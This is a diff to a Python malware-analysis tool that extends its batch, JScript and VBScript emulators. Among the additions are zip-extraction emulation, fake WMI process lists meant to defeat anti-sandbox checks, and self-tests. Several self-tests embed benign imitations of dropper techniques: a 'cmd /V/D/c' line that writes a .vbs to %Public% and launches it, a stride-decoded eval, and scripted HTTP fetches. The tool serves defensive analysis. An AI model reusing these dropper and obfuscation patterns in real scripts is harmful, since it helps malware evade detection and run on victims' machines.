+        cmds = [expanded] if (cmdline_mode and _BAT_CMDLINE_RX.match(expanded)) else _bat_split_commands(expanded)
+        for cmd in cmds:
             target = _bat_exec(cmd, st)
             if target:
                 break
@@ -10017,7 +10418,7 @@ def _eng_bat_expander(ctx: AnalysisContext, layer: Layer) -> list[Child] | None:
     if not text.strip() or len(text) > LIMITS["max_regex_input"]:
         return None
     t0 = time.time()
-    st = _bat_run(text, script_size=layer.size)
+    st = _bat_run(text, cmdline_mode=bat_is_cmdline(text), script_size=layer.size)
     fps = bat_fingerprint(text)
     if fps:
         st.tech(fps[0]["technique"])
@@ -10031,6 +10432,14 @@ def _eng_bat_expander(ctx: AnalysisContext, layer: Layer) -> list[Child] | None:
                               source=layer.label(), note="; ".join(st.notes)[:500],
                               meta={"techniques": list(st.techniques), "fingerprints": meta_fp,
                                     "tags": ["anti-sandbox"] if st.notes else []}))
+    for path, body in st.files:
+        data = body.encode("utf-8")
+        if len(body.strip()) >= 8 and not _bat_seen(ctx, layer, data):
+            ext = path.rsplit(".", 1)[-1].lower()
+            children.append(Child(data=data, technique="Script file written by the batch (echo/set /p > file)",
+                                  engine="bat-expander", kind="script",
+                                  name=_bat_ntpath.basename(path)[:80], source=f"{layer.label()} -> {path}",
+                                  meta={"written_path": path, "written_ext": ext}))
     for ps in st.ps_extra:
         data = ps.encode("utf-8")
         if not _bat_seen(ctx, layer, data):
@@ -10185,6 +10594,20 @@ def _st_bat_state_machine() -> None:
     assert "echo hello" not in st.out, st.out
     kids = _bat_ps_children(['"%~$PATH:P" -w 1 -noni -e ' + "QQBCAEMA" * 8])
     assert kids and kids[0].startswith("powershell.exe -w 1 -noni -e "), kids
+
+
+@selftest("batch: cmd /V/D/c command line, same-line vars, set /p written script file", "scripts")
+def _st_bat_cmdline_write() -> None:
+    line = ('cmd /V/D/c "set E=.vb&&set B= m = ^"WScQQript.EcQQho^": GetObject(m)&&set Q=QQ&&'
+            'set/p z="%B:QQ=%"<nul > %Public%\\hello%E%s|start cmd /c start %Public%\\hello%E%s"')
+    assert bat_is_cmdline(line) and not bat_is_cmdline("@echo off\necho hello\n")
+    st = _bat_run(line, cmdline_mode=True)
+    assert st.files, st.out
+    path, body = st.files[0]
+    assert path.lower().endswith("\\users\\public\\hello.vbs") and "WScript.Echo" in body, st.files
+    assert "GetObject(m)" in body, body
+    # a '(' inside an argument is not a block: && after it still splits
+    assert "echo hello" in bat_expand("@echo off\nset v=a(b&&echo hello\n"), bat_expand("set v=a(b&&echo hello\n")
 
 
 # ----- part: 45_beautify.py ----------------------------------------------
@@ -11014,7 +11437,10 @@ def emu_children(ctx: Any, layer: Any, res: dict, engine_name: str, eval_lang: s
         if len(children) >= cap or not child.data.strip():
             return
         sha = sha256_hex(child.data)
-        if sha in seen or ctx.find_layer_by_hash(sha) is not None:
+        # Content that already exists elsewhere in the graph is still returned: the
+        # pipeline then records this layer as "decoded" (duplicate_of) instead of
+        # leaving it as an undecoded obfuscated layer.
+        if sha in seen:
             return
         seen.add(sha)
         children.append(child)
@@ -11094,7 +11520,7 @@ _JSEMU_PRELUDE = r"""
 var CFG = __NPA_CFG__;
 var MAXS = 1048576, MAXN = 500, MAXF = 16777216;
 var cap = {evals: [], runs: [], urls: [], files: {}, objects: [], output: [], writes: [], strings: [], errors: []};
-var objSeen = new Set(), fsIdx = {}, timers = [], timerId = 1, tempCounter = 4242;
+var objSeen = new Set(), fsIdx = {}, timers = [], timerId = 1, tempCounter = 4242, httpCount = 0;
 var realEval = G.eval, RealFunction = G.Function, realFCC = String.fromCharCode;
 function str(v) { try { if (v === undefined) return ""; if (v === null) return "null"; return String(v); } catch (e) { return ""; } }
 function clip(s, n) { s = str(s); n = n || MAXS; return s.length > n ? s.slice(0, n) : s; }
@@ -11102,7 +11528,12 @@ function push(list, v) { if (list.length < MAXN) list.push(clip(v)); }
 function logObj(s) { s = clip(s, 600); if (!objSeen.has(s) && cap.objects.length < MAXN) { objSeen.add(s); cap.objects.push(s); } }
 function addUrl(u) { u = str(u).trim(); if (u) push(cap.urls, u); }
 function argList(a) { return Array.prototype.slice.call(a).map(function (x) { return clip(x, 300); }).join(", "); }
-function evalCode(code) { push(cap.evals, code); return realEval(code); }
+var RealSyntaxError = G.SyntaxError, evalBad = [];
+function evalCode(code) {
+  var i = cap.evals.length; push(cap.evals, code);
+  try { return realEval(code); }
+  catch (e) { if (e instanceof RealSyntaxError && i < MAXN && evalBad.length < MAXN) evalBad.push(i); throw e; }
+}
 function addTimer(fn, args) { var id = timerId++; if (timers.length < 1000) timers.push({id: id, fn: fn, args: args || []}); return id; }
 function clearTimer(id) { timers = timers.filter(function (t) { return t.id !== id; }); }
 
@@ -11117,6 +11548,40 @@ var FakeFunction = function Function() {
 FakeFunction.prototype = RealFunction.prototype;
 Object.defineProperty(RealFunction.prototype, "constructor", {value: FakeFunction, writable: true, configurable: true});
 G.Function = FakeFunction;
+/* ---- JScript (WSH / HTA) Error semantics ----
+   JScript: new Error(number, description) -> .number, .description (= .message);
+   new Error(description) -> number 0.  V8 would put the first argument in
+   .message and has no .description/.number, which breaks decoders keyed on it. */
+if (CFG.jscript_errors) {
+  var RealError = G.Error, EP = RealError.prototype;
+  var jsDefaultNumber = function (e) {
+    if (e instanceof TypeError) return -2146823281;      /* 0x800A138F object expected */
+    if (e instanceof ReferenceError) return -2146823279; /* 0x800A1391 'x' is undefined */
+    if (e instanceof SyntaxError) return -2146827286;    /* 0x800A03EA syntax error */
+    if (e instanceof RangeError) return -2146823266;     /* 0x800A139E */
+    return 0;
+  };
+  var ownProp = function (o, k, v) { Object.defineProperty(o, k, {value: v, writable: true, configurable: true, enumerable: false}); };
+  Object.defineProperty(EP, "description", {configurable: true, enumerable: false,
+    get: function () { return str(this.message); }, set: function (v) { ownProp(this, "description", v); ownProp(this, "message", str(v)); }});
+  Object.defineProperty(EP, "number", {configurable: true, enumerable: false,
+    get: function () { return jsDefaultNumber(this); }, set: function (v) { ownProp(this, "number", v); }});
+  var JError = function Error(a, b) {
+    var num = 0, desc = "";
+    if (arguments.length >= 2) { num = Number(a); if (isNaN(num)) num = 0; desc = str(b); }
+    else if (arguments.length === 1) {
+      if (typeof a === "number") { num = a; desc = ""; } else desc = str(a);
+    }
+    var e = Reflect.construct(RealError, [desc], new.target || JError);
+    ownProp(e, "number", num); ownProp(e, "description", desc);
+    return e;
+  };
+  JError.prototype = EP;
+  Object.defineProperty(EP, "constructor", {value: JError, writable: true, configurable: true, enumerable: false});
+  try { Object.setPrototypeOf(JError, RealError); } catch (e) {}
+  if (RealError.captureStackTrace) JError.captureStackTrace = RealError.captureStackTrace;
+  G.Error = JError;
+}
 G.setTimeout = function setTimeout(fn, ms) { if (typeof fn === "string") push(cap.evals, fn); return addTimer(fn, Array.prototype.slice.call(arguments, 2)); };
 G.setInterval = G.setTimeout;
 G.setImmediate = function (fn) { return addTimer(fn, Array.prototype.slice.call(arguments, 1)); };
@@ -11322,6 +11787,7 @@ function mkHttp(progid) {
     open: function (m, u) { this.__url = str(u); addUrl(u); logObj(progid + ".open " + str(m) + " " + str(u)); this.readyState = 1; },
     setRequestHeader: function (h, v) { logObj(progid + ".setRequestHeader " + str(h) + ": " + clip(v, 200)); },
     send: function (body) {
+      httpCount++;
       if (body !== undefined && body !== null && str(body)) logObj(progid + ".send body: " + clip(body, 300));
       this.readyState = 4; this.status = 200; this.statusText = "OK"; this.responseText = CFG.fake; this.responseBody = CFG.fake; this.responseStream = CFG.fake;
       if (typeof this.onreadystatechange === "function") { try { this.onreadystatechange(); } catch (e) {} }
@@ -11537,7 +12003,22 @@ Object.defineProperty(G, "__npa_dump", {enumerable: false, value: function () {
   var files = [];
   for (var p in cap.files) files.push({path: p, data: cap.files[p]});
   return JSON.stringify({evals: cap.evals, runs: cap.runs, urls: cap.urls, files: files, objects: cap.objects,
-    output: cap.output, writes: cap.writes, strings: cap.strings, errors: cap.errors});
+    output: cap.output, writes: cap.writes, strings: cap.strings, errors: cap.errors, eval_syntax_errors: evalBad,
+    http: httpCount});
+}});
+/* primitive globals the sample defined (context for emulating its eval'd children) */
+var preludeNames = new Set(Object.getOwnPropertyNames(G));
+Object.defineProperty(G, "__npa_globals", {enumerable: false, value: function () {
+  var out = {}, total = 0, names = Object.getOwnPropertyNames(G);
+  for (var i = 0; i < names.length && i < 5000; i++) {
+    var k = names[i]; if (preludeNames.has(k) || !/^[A-Za-z_$][\w$]*$/.test(k)) continue;
+    var v; try { v = G[k]; } catch (e) { continue; }
+    var t = typeof v;
+    if (t === "string") { if (v.length > 131072 || total + v.length > 524288) continue; total += v.length; }
+    else if (t !== "number" && t !== "boolean") continue;
+    out[k] = v;
+  }
+  return JSON.stringify(out);
 }});
 })(globalThis);
 """
@@ -11599,6 +12080,31 @@ def _jsemu_cc_preprocess(code: str) -> str:
     return "".join(out)
 
 
+def _jsemu_is_garbage(text: str) -> bool:
+    """True for an eval'd string that is binary noise rather than code (mostly non-ASCII/control)."""
+    if not text:
+        return True
+    sample = text[:65536]
+    ok = sum(1 for c in sample if " " <= c <= "~" or c in "\t\r\n")
+    return ok / len(sample) < 0.6
+
+
+def _jsemu_context_js(globals_: dict) -> str:
+    """Re-create primitive globals as JS ``var`` statements (bounded)."""
+    parts: list[str] = []
+    total = 0
+    for k, v in (globals_ or {}).items():
+        if not isinstance(k, str) or not _JSR_IDENT_RE.match(k) or k in ("eval", "Function", "WScript", "WSH"):
+            continue
+        if isinstance(v, bool) or isinstance(v, (int, float)) or isinstance(v, str):
+            stmt = f"var {k} = {json.dumps(v)};"
+            if total + len(stmt) > 600_000:
+                break
+            total += len(stmt)
+            parts.append(stmt)
+    return "\n".join(parts)
+
+
 def _jsemu_guess_mode(code: str) -> str:
     if re.search(r"\bapp\s*\.\s*(alert|launchURL|setTimeOut|viewerVersion)|\bthis\s*\.\s*(exportDataObject|submitForm|getField|getAnnots)"
                  r"|\butil\s*\.\s*print[fd]|\bCollab\s*\.", code) and "WScript" not in code:
@@ -11610,7 +12116,8 @@ def _jsemu_guess_mode(code: str) -> str:
 
 @provide("js_emulate")
 def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
-               memory_mb: int | None = None, script_name: str = "sample.js") -> dict:
+               memory_mb: int | None = None, script_name: str = "sample.js",
+               jscript_errors: bool | None = None, context: str = "") -> dict:
     """Emulate JScript/JavaScript in a fresh V8 isolate with zero host bindings.
 
     ``mode`` is ``"wsh"`` (WScript + ActiveX), ``"browser"`` (HTA/HTML: window,
@@ -11618,9 +12125,16 @@ def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
     Returns ``{evals, runs, urls, files: [{path, data_b64}], objects, output,
     error}`` plus ``writes`` (document.write HTML) and ``strings`` (long
     String.fromCharCode/atob results).  Time and memory limits come from LIMITS.
+    ``jscript_errors`` (default: ``mode == "wsh"``) gives ``Error`` the JScript
+    ``new Error(number, description)`` semantics (``.number``/``.description``).
+    ``context`` is JS run first (separately; errors ignored): the primitive
+    globals of the parent script when emulating an eval'd child on its own.
+    Extra keys: ``globals`` (primitive globals the code defined), ``http``
+    (number of HTTP sends) and ``dropped_evals`` (eval'd strings that were not
+    parseable binary garbage, e.g. a decryption of the fake HTTP response).
     """
     res = emu_empty_result()
-    res.update({"writes": [], "strings": [], "mode": mode})
+    res.update({"writes": [], "strings": [], "mode": mode, "globals": {}, "http": 0, "dropped_evals": 0})
     mr_mod = optional_import("py_mini_racer")
     if mr_mod is None:
         res["error"] = "JS emulator unavailable (mini-racer not installed)"
@@ -11630,7 +12144,8 @@ def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
     timeout = float(timeout_s or LIMITS["emulator_timeout_s"])
     mem = int(memory_mb or LIMITS["emulator_memory_mb"]) * 1024 * 1024
     cfg = {"mode": mode, "env": EMU_FAKE_ENV, "special": EMU_SPECIAL_FOLDERS, "fake": EMU_FAKE_RESPONSE,
-           "scriptdir": EMU_SCRIPT_DIR, "scriptname": safe_filename(script_name, "sample.js")}
+           "scriptdir": EMU_SCRIPT_DIR, "scriptname": safe_filename(script_name, "sample.js"),
+           "jscript_errors": bool(mode == "wsh" if jscript_errors is None else jscript_errors)}
     prelude = _JSEMU_PRELUDE.replace("__NPA_CFG__", json.dumps(cfg))
     code = _jsemu_cc_preprocess((code or "").lstrip("\ufeff"))
     t0 = time.monotonic()
@@ -11638,6 +12153,9 @@ def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
     try:
         mr.set_hard_memory_limit(mem)
         mr.eval(prelude, timeout_sec=10)
+        if context:
+            with contextlib.suppress(Exception):
+                mr.eval(context + "\n;void 0;", timeout_sec=5, max_memory=mem)
         fatal = False
         try:
             mr.eval(code + "\n;void 0;", timeout_sec=timeout, max_memory=mem)
@@ -11673,13 +12191,27 @@ def js_emulate(code: str, mode: str = "wsh", timeout_s: float | None = None,
             res["error"] = res["error"] or "could not read emulator state"
             return res
         cap = json.loads(raw)
+        with contextlib.suppress(Exception):
+            g = json.loads(mr.eval("__npa_globals()", timeout_sec=5))
+            if isinstance(g, dict):
+                res["globals"] = g
     except Exception as exc:  # noqa: BLE001 - emulator must never raise
         res["error"] = f"emulator failure: {type(exc).__name__}: {exc}"[:300]
         return res
     finally:
         with contextlib.suppress(Exception):
             mr.close()
-    res["evals"] = _emu_dedupe(e for e in cap.get("evals", []) if e and e != EMU_FAKE_RESPONSE)
+    bad = {i for i in cap.get("eval_syntax_errors", []) if isinstance(i, int)}
+    evals = []
+    for i, e in enumerate(cap.get("evals", [])):
+        if not e or e == EMU_FAKE_RESPONSE:
+            continue
+        if i in bad and _jsemu_is_garbage(e):
+            res["dropped_evals"] += 1
+            continue
+        evals.append(e)
+    res["evals"] = _emu_dedupe(evals)
+    res["http"] = int(cap.get("http", 0) or 0)
     res["runs"] = _emu_dedupe(cap.get("runs", []))
     res["objects"] = _emu_dedupe(cap.get("objects", []))
     res["output"] = list(cap.get("output", []))[:_EMU_MAX_CAPTURE]
@@ -11740,7 +12272,16 @@ def _jsemu_engine(ctx: Any, layer: Any) -> list[Child] | None:
             text = dec(text)
     mode = _jsemu_layer_mode(layer, text)
     t0 = time.time()
-    res = js_emulate(text, mode=mode, script_name=layer.name or "sample.js")
+    # HTA scripts run in mshta's JScript engine: JScript Error semantics too.
+    jscript = mode == "wsh" or (layer.meta or {}).get("host") == "hta"
+    ctxmap = getattr(ctx, "_jsemu_context", None)
+    if not isinstance(ctxmap, dict):
+        ctxmap = {}
+        with contextlib.suppress(Exception):
+            ctx._jsemu_context = ctxmap
+    context = _jsemu_find_context(ctx, layer, ctxmap)
+    res = js_emulate(text, mode=mode, script_name=layer.name or "sample.js", jscript_errors=jscript,
+                     context=context)
     ms = int((time.time() - t0) * 1000)
     layer.meta["emulation"] = emu_summary_meta(res)
     ctx.audit_event("js-emulator", "emulate", detail=f"mode={mode} evals={len(res['evals'])} "
@@ -11749,7 +12290,44 @@ def _jsemu_engine(ctx: Any, layer: Any) -> list[Child] | None:
     for s in res.get("output", [])[:20]:
         if s:
             layer.notes.append(f"Emulator output: {s[:300]}")
-    return emu_children(ctx, layer, res, "js-emulator", eval_lang=None)
+    if res.get("dropped_evals"):
+        layer.notes.append(f"Emulator: {res['dropped_evals']} eval'd string(s) were unparseable binary "
+                           "(decryption of the emulator's fake download response) and were ignored")
+    kids = emu_children(ctx, layer, res, "js-emulator", eval_lang=None)
+    if kids and res.get("globals"):
+        # eval'd code runs in the parent's global scope: remember the parent's primitive
+        # globals so the child layer (and its descendants) can be emulated on its own.
+        cjs = _jsemu_context_js(res["globals"])
+        if cjs:
+            for k in kids:
+                if (k.meta or {}).get("capture") == "eval" and len(ctxmap) < 200:
+                    ctxmap.setdefault(sha256_hex(k.data), cjs)
+    if (not kids and res.get("http") and res.get("urls") and not res.get("evals")
+            and not res.get("runs") and not res.get("files")):
+        # The script's next stage is only obtainable from the network: nothing is left to
+        # decode offline.  Returning the layer itself makes the pipeline settle it ("final").
+        layer.meta["remote_stage"] = True
+        layer.notes.append(f"Next stage is downloaded at runtime ({len(res['urls'])} URL(s) fetched in "
+                           "emulation); nothing further to decode offline")
+        return [Child(layer.data, technique="Emulated to network fetch (remote next stage)",
+                      engine="js-emulator", kind="script", lang=layer.lang, name=layer.name,
+                      source=layer.label(), meta={"capture": "settled"})]
+    return kids
+
+
+def _jsemu_find_context(ctx: Any, layer: Any, ctxmap: dict) -> str:
+    """Global-variable context recorded for this layer or its nearest ancestor."""
+    if not ctxmap:
+        return ""
+    by_id = {lyr.id: lyr for lyr in getattr(ctx, "layers", []) or []}
+    cur, hops = layer, 0
+    while cur is not None and hops < 64:
+        js = ctxmap.get(cur.sha256)
+        if js:
+            return js
+        cur = by_id.get(cur.parent) if cur.parent is not None else None
+        hops += 1
+    return ""
 
 
 # --- obfuscator.io string-array resolver (research items 15 + 16) -----------
@@ -12873,6 +13451,63 @@ def _st_jsemu_cc() -> None:
     assert res["output"] == ["cc"], (res, _jsemu_cc_preprocess(code))
 
 
+def _jsemu_stride_sample(payload: str = 'WScript.Echo("hello")', n: int = 3) -> str:
+    """Benign WSH sample: every-Nth-char string, stride from JScript ``new Error(1, N).description``,
+    run through ``this["ev" + "al"]``."""
+    junk = "".join(c + "xy"[: n - 1] for c in payload)
+    return ("function loa(a){return a}; var e = loa(new Error(1," + str(n) + ")); var t = +e.description;\n"
+            "var p1 = " + json.dumps(junk[: len(junk) // 2]) + "; var p2 = " + json.dumps(junk[len(junk) // 2:]) + ";\n"
+            "var X = p1 + p2; var rrr = 'ev'; var out = ''; var arr = X['spl' + 'it']('');\n"
+            "for (a = 0; a < arr.length; a += t) { out += arr[a]; }\n"
+            "if (t == " + str(n) + ") { f = rrr + 'a'; } if (t == " + str(n) + ") { f += 'l'; }\n"
+            "var g = this; var fn = g[f]; fn(out);\n")
+
+
+@selftest("js emulator: JScript Error(number, description) semantics + this['ev'+'al']", "emulators")
+def _st_jsemu_jscript_error() -> None:
+    res = js_emulate(_jsemu_stride_sample())
+    assert res["output"] == ["hello"], res
+    assert 'WScript.Echo("hello")' in res["evals"], res["evals"]
+    res = js_emulate("var e = new Error('boom'); WScript.Echo(e.number + '|' + e.description + '|' + e.message);"
+                     "try { null.x; } catch (z) { WScript.Echo(String(z.number) + '|' + (z.description === z.message)); }"
+                     "class Q extends Error {} WScript.Echo(String(new Q('q') instanceof Error));"
+                     "Function('WScript.Echo(\"fn\")')();")
+    assert res["output"] == ["0|boom|boom", "-2146823281|true", "true", "fn"], res
+    # browser (plain JavaScript) keeps V8 semantics
+    res = js_emulate("var e = new Error(1, 3); console.log(String(e.description) + '|' + e.message);", mode="browser")
+    assert res["output"] == ["undefined|1"], res
+
+
+@selftest("js emulator: HTTP GET retry loop captured, virtual Sleep, garbage eval dropped", "emulators")
+def _st_jsemu_http_retry() -> None:
+    code = ("var a = new ActiveXObject('MSXML2.XMLHTTP'); var base = 'https://login.' + 'example' + '.test/';\n"
+            "for (var i = 1; i <= 5; i++) { try { a.open('GET', base + 'x', false); a.send(null); break; }"
+            " catch (e) { WScript.Sleep(5000); } }\n"
+            "var w = new ActiveXObject('WinHttp.WinHttpRequest.5.1'); w.Open('GET', base + 'y', false); w.Send();\n"
+            "var k = a.responseText, o = '';\n"
+            "for (var j = 0; j < 40; j++) o += String.fromCharCode((k.charCodeAt(j % k.length) * 7 + j) % 32 + 1);\n"
+            "WScript.Echo(String(a.status) + ' ' + (a.responseText.length > 0) + ' ' + w.Status);\n"
+            "try { eval(o); } catch (e) {}\n")
+    t0 = time.monotonic()
+    res = js_emulate(code)
+    assert time.monotonic() - t0 < 20
+    assert "https://login.example.test/x" in res["urls"] and "https://login.example.test/y" in res["urls"], res["urls"]
+    assert res["output"] == ["200 true 200"], res
+    assert res["http"] == 2 and res["dropped_evals"] == 1 and not res["evals"], res
+
+
+@selftest("js emulator: parent global context lets an eval'd child run on its own", "emulators")
+def _st_jsemu_context() -> None:
+    parent = "var host = 'login.example.test'; var tag = 'x'; eval(\"var h = new ActiveXObject('MSXML2.XMLHTTP');" \
+             " h.open('GET', 'https://' + host + '/' + tag, false); h.send();\");"
+    res = js_emulate(parent)
+    assert res["globals"].get("host") == "login.example.test" and len(res["evals"]) == 1, res
+    alone = js_emulate(res["evals"][0])
+    assert not alone["urls"], alone
+    ctxed = js_emulate(res["evals"][0], context=_jsemu_context_js(res["globals"]))
+    assert ctxed["urls"] == ["https://login.example.test/x"], ctxed
+
+
 @selftest("hta/wsf: script block extraction", "emulators")
 def _st_hta_extract() -> None:
     hta = ('<html><head><HTA:APPLICATION id="a"/><script type="text/javascript"><!--\nvar a = 1;\n//--></script>'
@@ -13792,6 +14427,9 @@ class _VbFso(_VbObj):
 
     def m_movefile(self, s: Any = None, d: Any = None) -> None:
         self._copy("MoveFile", s, d)
+        src, dst = _vb_str(s).replace("/", "\\").lower(), _vb_str(d).replace("/", "\\").lower()
+        if src != dst and dst in self.emu.files:
+            self.emu.files.pop(src, None)
 
     def m_deletefile(self, p: Any = None, *a: Any) -> None:
         self.emu.log_obj(f"FileSystemObject.DeleteFile {_vb_str(p)}")
@@ -14049,11 +14687,121 @@ class _VbShellApp(_VbObj):
     def m_open(self, p: Any = None) -> None:
         self.emu.add_run(_vb_str(p))
 
-    def m_namespace(self, p: Any = None) -> _VbGeneric:
-        return _VbGeneric(self.emu, f"Shell.Application.Namespace({_vb_str(p)})")
+    def m_namespace(self, p: Any = None) -> "_VbShellFolder":
+        return _VbShellFolder(self.emu, _vb_str(p))
 
     def m_windows(self) -> _VbCollection:
         return _VbCollection(self.emu)
+
+
+_VB_UNZIP_MAX_FILES = 64
+#: a member that is larger than a layer may be (padded/inflated payload) is
+#: captured truncated anyway; keep only its head so downstream hashing/scans stay fast
+_VB_UNZIP_OVERSIZE_KEEP = 16 * 1024 * 1024
+
+
+class _VbShellItems(_VbCollection):
+    """``Folder.Items()``: for a zip "folder" the archive members (unzip via CopyHere)."""
+
+    progid = "FolderItems"
+
+    def __init__(self, emu: "_VbInterp", folder: "_VbShellFolder") -> None:
+        super().__init__(emu, [])
+        self.folder = folder
+        self.items = [_VbGeneric(emu, f"FolderItem {n}") for n, _d in folder.members()]
+
+
+class _VbShellFolder(_VbObj):
+    """``Shell.Application.Namespace(path)``; zip files behave like folders (built-in unzip)."""
+
+    progid = "Shell.Folder"
+
+    def __init__(self, emu: "_VbInterp", path: str) -> None:
+        super().__init__(emu)
+        self.path = path
+        self.props.update({"title": path.rstrip("\\").rsplit("\\", 1)[-1]})
+
+    def members(self) -> list[tuple[str, bytes]]:
+        """(name, data) of the zip archive at this path, bounded; [] when not a zip."""
+        data = self.emu.fs_read(self.path)
+        if not data or not data.startswith(b"PK"):
+            return []
+        cache: dict = self.emu.__dict__.setdefault("unzip_cache", {})
+        ck = (self.path.lower(), len(data), hash(data[:4096]), hash(data[-4096:]))
+        if ck not in cache:
+            cache.clear()
+            cache[ck] = self._unzip(data)
+        return cache[ck]
+
+    def _unzip(self, data: bytes) -> list[tuple[str, bytes]]:
+        out: list[tuple[str, bytes]] = []
+        total = 0
+        with contextlib.suppress(zipfile.BadZipFile, OSError, ValueError, RuntimeError, NotImplementedError,
+                                 EOFError):
+            with zipfile.ZipFile(io.BytesIO(data)) as zf:
+                for info in zf.infolist()[:_VB_UNZIP_MAX_FILES]:
+                    room = LIMITS["max_layer_bytes"] - total
+                    if info.is_dir() or info.flag_bits & 1 or room <= 0:
+                        continue
+                    if info.file_size > LIMITS["max_layer_bytes"]:
+                        room = min(room, _VB_UNZIP_OVERSIZE_KEEP)
+                    blob, size, digest = self._read_member(zf, info, room)
+                    total += len(blob)
+                    name = info.filename.replace("/", "\\")
+                    if size > len(blob):
+                        self.emu.log_obj(f"Shell.Folder zip member {name}: {size} bytes (sha256 {digest}), "
+                                         f"captured first {len(blob)} bytes (size limit; padded payload?)")
+                    out.append((name, blob))
+        return out
+
+    @staticmethod
+    def _read_member(zf: zipfile.ZipFile, info: zipfile.ZipInfo, room: int) -> tuple[bytes, int, str]:
+        """Stream a member: keep at most ``room`` bytes, but hash/count all of it (bounded at 1 GiB)."""
+        keep = bytearray()
+        h = hashlib.sha256()
+        size = 0
+        with zf.open(info) as fh:
+            while size < (1 << 30):
+                chunk = fh.read(1 << 20)
+                if not chunk:
+                    break
+                h.update(chunk)
+                size += len(chunk)
+                if len(keep) < room:
+                    keep += chunk[: room - len(keep)]
+        return bytes(keep), size, h.hexdigest()
+
+    def m_items(self) -> _VbShellItems:
+        self.emu.log_obj(f"Shell.Folder.Items {self.path}")
+        return _VbShellItems(self.emu, self)
+
+    def m_self(self) -> _VbGeneric:
+        g = _VbGeneric(self.emu, f"FolderItem {self.path}")
+        g.props.update({"path": self.path, "name": self.props["title"]})
+        return g
+
+    def m_parsename(self, n: Any = None) -> _VbGeneric:
+        g = _VbGeneric(self.emu, f"FolderItem {_vb_str(n)}")
+        g.props.update({"path": self.path.rstrip("\\") + "\\" + _vb_str(n), "name": _vb_str(n)})
+        return g
+
+    def m_copyhere(self, src: Any = None, opts: Any = None) -> None:
+        """Extract zip members (``Namespace(zip).Items()``) into this folder's path."""
+        self.emu.log_obj(f"Shell.Folder.CopyHere -> {self.path}")
+        if isinstance(src, _VbShellItems):
+            for name, blob in src.folder.members():
+                self.emu.fs_write(self.path.rstrip("\\") + "\\" + name, blob, False)
+                self.emu.log_obj(f"Shell.Folder.CopyHere extracted {name} ({len(blob)} bytes) from {src.folder.path}")
+        elif isinstance(src, _VbShellFolder):
+            for name, blob in src.members():
+                self.emu.fs_write(self.path.rstrip("\\") + "\\" + name, blob, False)
+        elif isinstance(src, str):
+            data = self.emu.fs_read(src)
+            if data is not None:
+                self.emu.fs_write(self.path.rstrip("\\") + "\\" + src.rsplit("\\", 1)[-1], data, False)
+
+    def m_movehere(self, src: Any = None, opts: Any = None) -> None:
+        self.m_copyhere(src, opts)
 
 
 class _VbDomNode(_VbObj):
@@ -14117,6 +14865,178 @@ class _VbWmiProcess(_VbObj):
         return 0
 
 
+#: Realistic process list for WMI Win32_Process queries (anti-sandbox scripts
+#: count processes and bail out on a near-empty machine).
+_VB_WMI_PROCS = (
+    "System Idle Process", "System", "Registry", "smss.exe", "csrss.exe", "wininit.exe", "csrss.exe",
+    "winlogon.exe", "services.exe", "lsass.exe", "svchost.exe", "fontdrvhost.exe", "svchost.exe", "dwm.exe",
+    "svchost.exe", "svchost.exe", "svchost.exe", "spoolsv.exe", "svchost.exe", "MsMpEng.exe", "svchost.exe",
+    "SearchIndexer.exe", "sihost.exe", "svchost.exe", "taskhostw.exe", "explorer.exe", "ctfmon.exe",
+    "StartMenuExperienceHost.exe", "RuntimeBroker.exe", "SearchApp.exe", "RuntimeBroker.exe",
+    "SecurityHealthSystray.exe", "SecurityHealthService.exe", "OneDrive.exe", "msedge.exe", "msedge.exe",
+    "msedge.exe", "OUTLOOK.EXE", "WINWORD.EXE", "Teams.exe", "conhost.exe", "audiodg.exe", "wscript.exe",
+)
+_VB_WMI_SYS32 = {"smss.exe", "csrss.exe", "wininit.exe", "winlogon.exe", "services.exe", "lsass.exe", "svchost.exe",
+                 "fontdrvhost.exe", "dwm.exe", "spoolsv.exe", "sihost.exe", "taskhostw.exe", "ctfmon.exe",
+                 "runtimebroker.exe", "securityhealthsystray.exe", "securityhealthservice.exe", "conhost.exe",
+                 "audiodg.exe", "wscript.exe", "searchindexer.exe"}
+
+
+def _vb_wmi_rows(cls: str, emu: "_VbInterp") -> list[dict[str, Any]]:
+    """Plausible WMI instances for the common reconnaissance classes."""
+    c = cls.lower()
+    host, user = emu.env.get("COMPUTERNAME", "DESKTOP-NPA01"), emu.env.get("USERNAME", "user")
+    if c in ("win32_process", "cim_process"):
+        rows = []
+        for i, n in enumerate(_VB_WMI_PROCS):
+            pid = 0 if i == 0 else 4 if i == 1 else 400 + i * 148
+            low = n.lower()
+            if low in _VB_WMI_SYS32:
+                path = "C:\\Windows\\System32\\" + n
+            elif low == "explorer.exe":
+                path = "C:\\Windows\\explorer.exe"
+            elif low.endswith(".exe"):
+                path = "C:\\Program Files\\" + n.rsplit(".", 1)[0] + "\\" + n
+            else:
+                path = ""
+            cmd = (f'"{path}" ' + ("-k netsvcs -p" if low == "svchost.exe" else "")).strip() if path else ""
+            if low == "wscript.exe":
+                cmd = f'"{path}" "{EMU_SCRIPT_DIR}\\sample.vbs"'
+            rows.append({"name": n, "caption": n, "processid": pid, "parentprocessid": 4 if pid else 0,
+                         "executablepath": path, "commandline": cmd, "handle": str(pid),
+                         "sessionid": 1 if i > 21 else 0, "threadcount": 4 + i % 13,
+                         "workingsetsize": str(4_000_000 + i * 1_234_567)})
+        return rows
+    if c == "win32_computersystem":
+        return [{"name": host, "caption": host, "manufacturer": "Dell Inc.", "model": "Latitude 7420",
+                 "domain": "WORKGROUP", "username": f"{host}\\{user}", "numberofprocessors": 1,
+                 "numberoflogicalprocessors": 8, "totalphysicalmemory": "17031761920", "partofdomain": False,
+                 "systemtype": "x64-based PC", "hypervisorpresent": False}]
+    if c == "win32_operatingsystem":
+        return [{"caption": "Microsoft Windows 10 Pro", "name": "Microsoft Windows 10 Pro|C:\\Windows",
+                 "version": "10.0.19045", "buildnumber": "19045", "osarchitecture": "64-bit",
+                 "csname": host, "registereduser": user, "systemdirectory": "C:\\Windows\\system32",
+                 "windowsdirectory": "C:\\Windows", "totalvisiblememorysize": "16632580",
+                 "freephysicalmemory": "7340032", "oslanguage": 1033, "locale": "0409", "countrycode": "1",
+                 "lastbootuptime": "20260101080000.500000+000", "installdate": "20240315101500.000000+000",
+                 "numberofprocesses": len(_VB_WMI_PROCS), "producttype": 1}]
+    if c == "win32_processor":
